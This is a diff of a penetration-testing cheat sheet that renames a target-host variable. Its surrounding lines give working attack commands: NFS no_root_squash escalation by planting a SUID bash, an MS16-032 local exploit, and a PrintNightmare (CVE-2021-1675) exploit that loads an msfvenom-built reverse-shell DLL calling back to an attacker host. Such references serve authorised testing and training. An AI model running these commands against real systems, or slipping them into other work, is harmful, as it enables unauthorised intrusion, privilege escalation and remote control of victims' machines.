@@ -583,12 +583,12 @@ ls -l /tmp/pspy* 2&gt;/dev/null &amp;&amp; /tmp/pspy -pf -i 1000
 <summary>12.20 NFS / RPC / Network Filesystems</summary>
 <div class="refFormatNotes"><p><b>When to use:</b> Use this when NFS exports or RPC services are reachable and exports look permissive.</p><p><b>Needs:</b> export list and no_root_squash or writable share evidence.</p></div>
 <p><code>[LINUX:NFS]</code></p>
-<pre class="ref-code"><code class="language-bash"># $TARGET = the NFS server IP (from the enumeration notes — the host that
+<pre class="ref-code"><code class="language-bash"># $TARGET_HOST = the NFS server IP (from the enumeration notes — the host that
 # exports the share, not the host you are escalating on):
-export TARGET='<nfs-server-ip>'
+export TARGET_HOST='<nfs-server-ip>'
 cat /etc/exports 2&gt;/dev/null
-showmount -e "$TARGET"
-rpcinfo -p "$TARGET"
+showmount -e "$TARGET_HOST"
+rpcinfo -p "$TARGET_HOST"
 mount
 findmnt
 </code></pre>
@@ -605,7 +605,7 @@ creation/modification of a privileged file.</p>
 # reachable from a client you control. Validate, then roll back.
 mkdir -p /tmp/mnt
 # vers=3 first; if the server offers only v4, this fails — retry with vers=4:
-mount -t nfs -o vers=3 "$TARGET":/export /tmp/mnt || mount -t nfs -o vers=4 "$TARGET":/export /tmp/mnt
+mount -t nfs -o vers=3 "$TARGET_HOST":/export /tmp/mnt || mount -t nfs -o vers=4 "$TARGET_HOST":/export /tmp/mnt
 findmnt -o OPTIONS /tmp/mnt  # nosuid/noexec blocks the SUID bash below — remount or park it if set
 cp /bin/bash /tmp/mnt/bash
 chmod +s /tmp/mnt/bash
@@ -2336,8 +2336,8 @@ powershell -NoProfile -Command "Get-HotFix | Sort-Object InstalledOn -Descending
 #   &amp; { . .\Sherlock.ps1; Find-AllVulns }
 
 # ── KEY EXPLOITS ──
-# $TARGET = the host under test (target IP from the enumeration notes):
-#   export TARGET='<target-ip>'   (Kali) — $TARGET is used below and in the AD chain.
+# $TARGET_HOST = the host under test (target IP from the enumeration notes):
+#   export TARGET_HOST='<target-ip>'   (Kali) — $TARGET_HOST is used below and in the AD chain.
 # MS16-032 — Win7-10 / 2008-2012R2:
 # Download/dot-source the script FIRST — Invoke-MS16032 does not exist until
 # the MS16-032 script is on the target and dot-sourced (transfer it, §15.2):
@@ -2352,7 +2352,7 @@ Invoke-MS16032 -Application cmd.exe -commandline "/c whoami"  # validate primiti
 # exists yet in this section. Download CVE-2021-1675.py first, then set up the
 # share (§15.1: impacket-smbserver share /tmp/share) and create evil.dll:
 #   msfvenom -p windows/x64/shell_reverse_tcp LHOST=$LHOST LPORT=$LPORT -f dll -o /tmp/share/evil.dll
-python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET" -dc-ip "$DC_IP" "\\$LHOST\share\evil.dll"  # omit :password; prefer the PoC's interactive prompt
+python3 CVE-2021-1675.py "$DOMAIN/$AUTH_USER@$TARGET_HOST" -dc-ip "$DC_IP" "\\$LHOST\share\evil.dll"  # omit :password; prefer the PoC's interactive prompt
 
 # CVE-2020-0796 — SMBGhost (Win10 1903/1909 — not 2004+):
 # Local LPE only (not remote — don't confuse versions)
